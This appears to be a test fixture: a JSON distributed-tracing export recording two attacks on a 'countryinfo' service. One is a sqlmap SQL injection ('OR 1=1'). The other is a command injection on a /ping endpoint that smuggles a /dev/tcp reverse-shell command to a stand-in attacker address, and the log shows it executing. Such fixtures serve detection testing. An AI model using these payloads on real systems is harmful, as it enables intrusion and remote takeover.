@@ -1,0 +1,272 @@
+{
+ "data": [
+  {
+   "traceID": "41a91cc25ec5659c4b7457b2cee7537f",
+   "spans": [
+    {
+     "traceID": "41a91cc25ec5659c4b7457b2cee7537f",
+     "spanID": "8312b9d366245765",
+     "operationName": "GET /user",
+     "flags": 1,
+     "startTime": 1797495014000000,
+     "duration": 18000,
+     "tags": [
+      {
+       "key": "http.request.method",
+       "type": "string",
+       "value": "GET"
+      },
+      {
+       "key": "url.path",
+       "type": "string",
+       "value": "/user"
+      },
+      {
+       "key": "url.query",
+       "type": "string",
+       "value": "name=' OR '1'='1"
+      },
+      {
+       "key": "client.address",
+       "type": "string",
+       "value": "203.0.113.66"
+      },
+      {
+       "key": "user_agent.original",
+       "type": "string",
+       "value": "sqlmap/1.9#stable (https://sqlmap.org)"
+      },
+      {
+       "key": "http.response.status_code",
+       "type": "int64",
+       "value": 500
+      },
+      {
+       "key": "span.kind",
+       "type": "string",
+       "value": "server"
+      },
+      {
+       "key": "error",
+       "type": "bool",
+       "value": true
+      }
+     ],
+     "logs": [],
+     "processID": "p1",
+     "warnings": null,
+     "references": []
+    },
+    {
+     "traceID": "41a91cc25ec5659c4b7457b2cee7537f",
+     "spanID": "5647e6fcc90d154d",
+     "operationName": "SELECT countryinfo",
+     "flags": 1,
+     "startTime": 1797495014002000,
+     "duration": 6000,
+     "tags": [
+      {
+       "key": "db.system.name",
+       "type": "string",
+       "value": "sqlite"
+      },
+      {
+       "key": "db.query.text",
+       "type": "string",
+       "value": "SELECT * FROM users WHERE name = '' OR '1'='1'"
+      },
+      {
+       "key": "error.type",
+       "type": "string",
+       "value": "sqlite3.OperationalError"
+      },
+      {
+       "key": "span.kind",
+       "type": "string",
+       "value": "client"
+      },
+      {
+       "key": "error",
+       "type": "bool",
+       "value": true
+      }
+     ],
+     "logs": [],
+     "processID": "p1",
+     "warnings": null,
+     "references": [
+      {
+       "refType": "CHILD_OF",
+       "traceID": "41a91cc25ec5659c4b7457b2cee7537f",
+       "spanID": "8312b9d366245765"
+      }
+     ]
+    }
+   ],
+   "processes": {
+    "p1": {
+     "serviceName": "countryinfo",
+     "tags": [
+      {
+       "key": "service.version",
+       "type": "string",
+       "value": "1.0.0"
+      },
+      {
+       "key": "k8s.namespace.name",
+       "type": "string",
+       "value": "test-files"
+      },
+      {
+       "key": "k8s.pod.name",
+       "type": "string",
+       "value": "countryinfo-7d9f8b6c5d-x2k4p"
+      },
+      {
+       "key": "k8s.node.name",
+       "type": "string",
+       "value": "worker-1"
+      },
+      {
+       "key": "host.name",
+       "type": "string",
+       "value": "countryinfo-7d9f8b6c5d-x2k4p"
+      }
+     ]
+    }
+   },
+   "warnings": null
+  },
+  {
+   "traceID": "545a70019936cf88744185133577a965",
+   "spans": [
+    {
+     "traceID": "545a70019936cf88744185133577a965",
+     "spanID": "0328c63a0b154f9e",
+     "operationName": "GET /ping",
+     "flags": 1,
+     "startTime": 1797495125000000,
+     "duration": 1200000,
+     "tags": [
+      {
+       "key": "http.request.method",
+       "type": "string",
+       "value": "GET"
+      },
+      {
+       "key": "url.path",
+       "type": "string",
+       "value": "/ping"
+      },
+      {
+       "key": "url.query",
+       "type": "string",
+       "value": "host=127.0.0.1;sh -i >& /dev/tcp/203.0.113.66/4444 0>&1"
+      },
+      {
+       "key": "client.address",
+       "type": "string",
+       "value": "203.0.113.66"
+      },
+      {
+       "key": "user_agent.original",
+       "type": "string",
+       "value": "curl/8.11.0"
+      },
+      {
+       "key": "http.response.status_code",
+       "type": "int64",
+       "value": 200
+      },
+      {
+       "key": "span.kind",
+       "type": "string",
+       "value": "server"
+      }
+     ],
+     "logs": [],
+     "processID": "p1",
+     "warnings": null,
+     "references": []
+    },
+    {
+     "traceID": "545a70019936cf88744185133577a965",
+     "spanID": "356324ceff8bcd8f",
+     "operationName": "exec ping",
+     "flags": 1,
+     "startTime": 1797495125003000,
+     "duration": 1190000,
+     "tags": [
+      {
+       "key": "process.executable.name",
+       "type": "string",
+       "value": "sh"
+      },
+      {
+       "key": "process.command_line",
+       "type": "string",
+       "value": "ping -c 1 127.0.0.1;sh -i >& /dev/tcp/203.0.113.66/4444 0>&1"
+      },
+      {
+       "key": "process.exit.code",
+       "type": "int64",
+       "value": 0
+      },
+      {
+       "key": "span.kind",
+       "type": "string",
+       "value": "internal"
+      }
+     ],
+     "logs": [],
+     "processID": "p1",
+     "warnings": null,
+     "references": [
+      {
+       "refType": "CHILD_OF",
+       "traceID": "545a70019936cf88744185133577a965",
+       "spanID": "0328c63a0b154f9e"
+      }
+     ]
+    }
+   ],
+   "processes": {
+    "p1": {
+     "serviceName": "countryinfo",
+     "tags": [
+      {
+       "key": "service.version",
+       "type": "string",
+       "value": "1.0.0"
+      },
+      {
+       "key": "k8s.namespace.name",
+       "type": "string",
+       "value": "test-files"
+      },
+      {
+       "key": "k8s.pod.name",
+       "type": "string",
+       "value": "countryinfo-7d9f8b6c5d-x2k4p"
+      },
+      {
+       "key": "k8s.node.name",
+       "type": "string",
+       "value": "worker-1"
+      },
+      {
+       "key": "host.name",
+       "type": "string",
+       "value": "countryinfo-7d9f8b6c5d-x2k4p"
+      }
+     ]
+    }
+   },
+   "warnings": null
+  }
+ ],
+ "total": 0,
+ "limit": 0,
+ "offset": 0,
+ "errors": null
+}
